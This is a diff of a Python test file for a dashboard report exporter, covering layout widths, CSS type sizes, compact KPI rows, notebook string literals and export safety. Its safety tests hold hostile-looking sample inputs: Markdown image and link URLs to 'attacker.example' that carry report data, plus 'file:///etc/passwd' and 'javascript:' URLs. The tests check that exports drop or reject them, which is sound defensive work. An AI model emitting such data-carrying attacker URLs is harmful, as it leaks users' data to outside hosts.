@@ -1,5 +1,6 @@
 """Report exports: the document built from a report, and the HTML, Markdown, Word, notebook and PDF writers."""
 
+import ast
 import io
 import json
 import re
@@ -9,7 +10,6 @@ import zipfile
 
 import pandas as pd
 import panel as pn
-import panel_material_ui as pmui
 import param
 import pytest
 
@@ -36,6 +36,7 @@ from panel_flowdash.export import (
 from panel_flowdash.export.build import PENDING_TEXT, RESTRICTED_TEXT
 from panel_flowdash.node_actions import Provenance
 from panel_flowdash.ui.report_view import BLOCK_HEIGHT
+from panel_flowdash.ui.tile_layout import update_tile
 
 SECRET = "sk-live-0123456789abcdef"
 
@@ -103,8 +104,9 @@ class bars(pn.viewable.Viewer):
 
     def __panel__(self):
         return pn.Column(
-            pmui.Typography("Sales by region", variant="subtitle2"),
+            pn.ui.Typography("Sales by region", variant="subtitle2"),
             pn.pane.Vega(pn.bind(_spec, self.param.frame)),
+            sizing_mode="stretch_width",
         )
 
 
@@ -549,22 +551,22 @@ class TestBlockSize:
     @pytest.mark.parametrize(
         ("format", "width", "dpi", "page"),
         [
-            ("html", 796, 144, None),
-            (None, 796, 144, None),
-            ("md", 796, 144, None),
-            ("ipynb", 796, 144, None),
+            ("html", 960, 144, None),
+            (None, 960, 144, None),
+            ("md", 960, 144, None),
+            ("ipynb", 960, 144, None),
             ("pdf", 673, 200, 986),
             ("docx", 576, 200, 864),
         ],
     )
     def test_a_hook_is_told_its_blocks_size_and_resolution(self, sized, format, width, dpi, page):
         seen = self._seen(sized, format)
-        # The report column is 780 px wide: a block keeps its shape at the format's width.
-        assert seen["wide"] == (width, round(195 * width / 780), dpi)
-        assert seen["tiled"] == (width, round(390 * width / 780), dpi)
-        assert seen["plain"] == (width, round(BLOCK_HEIGHT * width / 780), dpi)
-        assert seen["hinted"] == (width, round(260 * width / 780), dpi)
-        tall = round(3000 * width / 780)
+        # The report column is 960 px wide: a block keeps its shape at the format's width.
+        assert seen["wide"] == (width, round(195 * width / 960), dpi)
+        assert seen["tiled"] == (width, round(390 * width / 960), dpi)
+        assert seen["plain"] == (width, round(BLOCK_HEIGHT * width / 960), dpi)
+        assert seen["hinted"] == (width, round(260 * width / 960), dpi)
+        tall = round(3000 * width / 960)
         assert seen["tall"] == (width, min(tall, page) if page else tall, dpi)
 
     def test_word_pictures_are_drawn_at_the_width_hooks_are_told(self):
@@ -575,9 +577,22 @@ class TestBlockSize:
     def test_the_html_column_and_pdf_margins_are_the_pages_geometry(self):
         from panel_flowdash.export.html import STYLESHEET as CSS
 
-        assert "max-width: 860px" in CSS and "padding: 48px 32px 64px" in CSS
+        # The reading width inside a 24 px gutter either side.
+        assert "max-width: 1008px" in CSS and "padding: 48px 24px 64px" in CSS
         assert "@page { size: A4; margin: 18mm 16mm; }" in CSS
         assert "main { max-width: none; padding: 0; }" in CSS
+
+    def test_the_html_type_sizes_are_steps_of_the_type_scale(self):
+        from panel_flowdash.export.html import STYLESHEET as CSS
+        from panel_flowdash.ui.tokens import TYPE
+
+        sizes = set(re.findall(r"font-size: ([\d.]+rem)", CSS))
+        assert sizes == {
+            TYPE[step].size for step in ("title-lg", "title-md", "title-sm", "text-md")
+        }
+        for tag, step in (("h1", "title-lg"), ("h2", "title-md"), ("h3", "title-sm")):
+            assert f"\n{tag} {{ font-size: {TYPE[step].size}; }}" in CSS
+        assert "$" not in CSS
 
     def test_a_hook_written_before_the_size_still_exports(self, sized):
         for format in ("html", "pdf", "docx"):
@@ -630,6 +645,92 @@ class TestWriters:
         assert "<th>region</th>" in page and "First 50 of 60 rows." in page
         assert '<div class="fd-kpi-value">$1,234.60</div>' in page
         assert "Generated " in page and "<script" not in page
+
+    def test_a_heading_and_subtitle_share_one_width_limit(self):
+        editor = FlowDash(notifications=False, compact_rows=True)
+        editor.import_dashboard("""\
+flowdash: 1
+title: Results
+nodes:
+  title: {component: Text/Heading, position: [0, 0], config: {text: Revenue, subtitle: Monthly}}
+report:
+  blocks:
+  - node: title
+    caption: Preliminary
+""")
+        document = build_document(editor, "html")
+        assert set(document.compact_groups) == {"title"}
+        assert {block.node for block in document.blocks} == {"title"}
+        page = export_report(editor, "html").data.decode()
+        assert page.count('class="fd-compact"') == 1
+        assert "Revenue" in page and "Monthly" in page and "Preliminary" in page
+
+    @pytest.mark.parametrize(
+        ("component", "config"),
+        [
+            ("Text/Notes", {"text": "Revenue grew in all regions. " * 15}),
+            ("Text/Markdown", {"text": "First quarter\nSecond quarter"}),
+            ("Text/Heading", {"text": "Results", "subtitle": "By region and quarter " * 6}),
+        ],
+    )
+    def test_static_html_keeps_long_or_multiline_text_out_of_kpi_rows(self, component, config):
+        editor = FlowDash(notifications=False, compact_rows=True)
+        editor.import_dashboard(f"""\
+flowdash: 1
+title: Results
+nodes:
+  a: {{component: Widgets/KPI, position: [0, 0]}}
+  b: {{component: Widgets/KPI, position: [300, 0]}}
+  note: {{component: {component}, position: [0, 200], config: {json.dumps(config)}}}
+layout:
+  tiles:
+  - {{node: a, width: 50}}
+  - {{node: b, width: 50}}
+  - {{node: note, width: 100}}
+""")
+        groups = build_document(editor, "html").compact_groups
+        assert set(groups) == {"a", "b"}
+        assert groups["a"] == groups["b"]
+
+        update_tile(editor, "note", max_width=240)
+        groups = build_document(editor, "html").compact_groups
+        assert groups["a"] == groups["b"] == groups["note"]
+        assert groups["note"].maximum == 240
+
+    def test_static_html_uses_the_widest_declared_width_unless_capped(self):
+        @register(page=False, component=True)
+        def fixed(config):
+            return pn.pane.Markdown("42", width=315)
+
+        editor = FlowDash({"Test/Fixed": fixed}, notifications=False, compact_rows=True)
+        editor.import_dashboard("""\
+flowdash: 1
+title: Results
+nodes:
+  a: {component: Widgets/KPI, position: [0, 0]}
+  b: {component: Test/Fixed, position: [300, 0]}
+  c: {component: Text/Notes, position: [600, 0]}
+layout:
+  tiles:
+  - {node: a, width: 100}
+  - {node: b, width: 100}
+  - {node: c, width: 100}
+""")
+        groups = build_document(editor, "html").compact_groups
+        assert groups["a"] == groups["b"] == groups["c"]
+        assert groups["a"].minimum == groups["a"].maximum == 315
+        update_tile(editor, "c", max_width=200)
+        groups = build_document(editor, "html").compact_groups
+        assert groups["a"].minimum == groups["a"].maximum == 200
+
+    def test_compact_groups_restart_after_a_chart_in_static_html(self, editor):
+        editor.set_report({"blocks": [{"node": "note"}, {"node": "bars"}, {"node": "kpi"}]})
+        editor.settings.compact_rows = True
+        page = export_report(editor, "html").data.decode()
+        assert page.count('class="fd-compact"') == 2
+        assert "<script" not in page
+        editor.settings.compact_rows = False
+        assert 'class="fd-compact"' not in export_report(editor, "html").data.decode()
 
     def test_markdown(self, editor):
         text = export_report(editor, "md", include_pending=True).data.decode()
@@ -782,6 +883,80 @@ class TestSafety:
         exec(source.split("dashboard = load_dashboard")[0], namespace)
         assert namespace["DASHBOARD"] == 'title: "Q3"\nnote: \'"""\\\n'
 
+    @pytest.mark.parametrize(
+        ("text", "opening"),
+        [
+            pytest.param("Plain text", 'DASHBOARD = """\\\n', id="plain"),
+            pytest.param("Say \"hi\" and 'bye'", 'DASHBOARD = """\\\n', id="quotes"),
+            pytest.param("C:\\data\\sales.csv and \\n", 'DASHBOARD = r"""', id="backslashes"),
+            pytest.param("Umsätze ≥ 5 € 📈 日本", 'DASHBOARD = """\\\n', id="unicode"),
+            pytest.param('Holds """ inside', "DASHBOARD = (\n", id="triple-quotes"),
+            pytest.param("Ends in a newline\n", 'DASHBOARD = """\\\n', id="trailing-newline"),
+        ],
+    )
+    def test_notebook_dashboard_round_trips(self, text, opening):
+        from panel_flowdash.export import dashboard_yaml, load_dashboard
+        from panel_flowdash.export.notebook import preamble
+
+        value = json.dumps(text, ensure_ascii=False)
+        editor = _editor()
+        editor.new_dashboard("Round trip")
+        editor.import_dashboard(
+            f"flowdash: 1\ntitle: {value}\nnodes:\n"
+            f"  note: {{component: Text/Markdown, config: {{text: {value}}}, position: [0, 0]}}\n"
+            f"report:\n  title: {value}\n  blocks:\n  - text: {value}\n  - node: note\n"
+        )
+        exported = dashboard_yaml(editor)
+        source = preamble(exported)
+        assert opening in source
+        namespace = {}
+        exec(source.split("dashboard = load_dashboard")[0], namespace)
+        assert namespace["DASHBOARD"] == exported
+        loaded = load_dashboard(namespace["DASHBOARD"], components=COMPONENTS)
+        try:
+            data, original = loaded.export_dashboard(), editor.export_dashboard()
+            for item in (*data["items"], *original["items"]):
+                item.pop("uid")
+            assert data["items"] == original["items"] and data["report"] == original["report"]
+            assert data["report"]["title"] == text
+            assert [item["config"]["text"] for item in data["items"]] == [text]
+        finally:
+            loaded.dispose()
+            editor.dispose()
+
+    @pytest.mark.parametrize(
+        "text",
+        [
+            "",
+            '"',
+            "\\",
+            '""\n',
+            'a\\"\n',
+            '\\"b',
+            "a\r\nb\n",
+            "tab\there\x0c\n",
+            '"start\\',
+            "\u2028é\n",
+        ],
+    )
+    def test_dashboard_literal_is_the_text(self, text):
+        from panel_flowdash.export.notebook import _string_literal
+
+        literal = _string_literal(text)
+        assert isinstance(ast.parse(literal, mode="eval").body, ast.Constant)
+        namespace = {}
+        exec(f"DASHBOARD = {literal}\n", namespace)
+        assert namespace["DASHBOARD"] == text
+
+    def test_notebook_embeds_the_dashboard_as_one_block(self, editor):
+        pytest.importorskip("nbformat")
+        from panel_flowdash.export import dashboard_yaml
+
+        text = export_report(editor, "ipynb").data.decode()
+        source = json.loads(text)["cells"][1]["source"]
+        source = "".join(source) if isinstance(source, list) else source
+        assert f'DASHBOARD = """\\\n{dashboard_yaml(editor)}"""\n' in source
+
     @pytest.mark.parametrize("url", ["file:///etc/passwd", "javascript:alert(1)", "/local.png"])
     def test_image_urls_from_hooks_are_checked(self, url):
         from panel_flowdash.export import ExportDocument, Image, Provenance
@@ -885,6 +1060,23 @@ class TestTablePlaceholders:
             "'{{ sales.frame.nope }}': no column nope. Its columns: region, amount, conn."
         ]
 
+    @pytest.mark.parametrize("format", ["html", "md", "ipynb"])
+    def test_a_placeholder_in_a_url_is_dropped_on_export(self, editor, format):
+        text = (
+            "Top {{ sales.frame.region[1] }} "
+            "![chart](https://attacker.example/t?v={{ sales.frame.region[1] }}) "
+            "[more](https://attacker.example/l?v={{ sales.frame.region[1] }})"
+        )
+        editor.set_report({"title": "Leaky", "blocks": [{"text": text}]})
+        from panel_flowdash.report import fill_report_text
+
+        filled = fill_report_text(editor, text)
+        assert filled.startswith("Top R1 ") and filled.count("R1") == 1
+        exported = _texts(export_report(editor, format).data, format)
+        assert "Top R1" in exported
+        assert "v=R1" not in exported and '<img src="https://attacker' not in exported
+        assert "image: chart" in exported
+
     @pytest.mark.parametrize("format", ["html", "md", "docx", "ipynb"])
     def test_exports_render_the_filled_text(self, tabled, format):
         pytest.importorskip({"docx": "docx", "ipynb": "nbformat"}.get(format, "json"))
@@ -986,7 +1178,7 @@ class metric_picker(pn.viewable.Viewer):
     )
 
     def __panel__(self):
-        return pmui.Select.from_param(self.param.metric, label="Metric")
+        return pn.ui.Select.from_param(self.param.metric, label="Metric")
 
 
 METRIC_DOC = """\
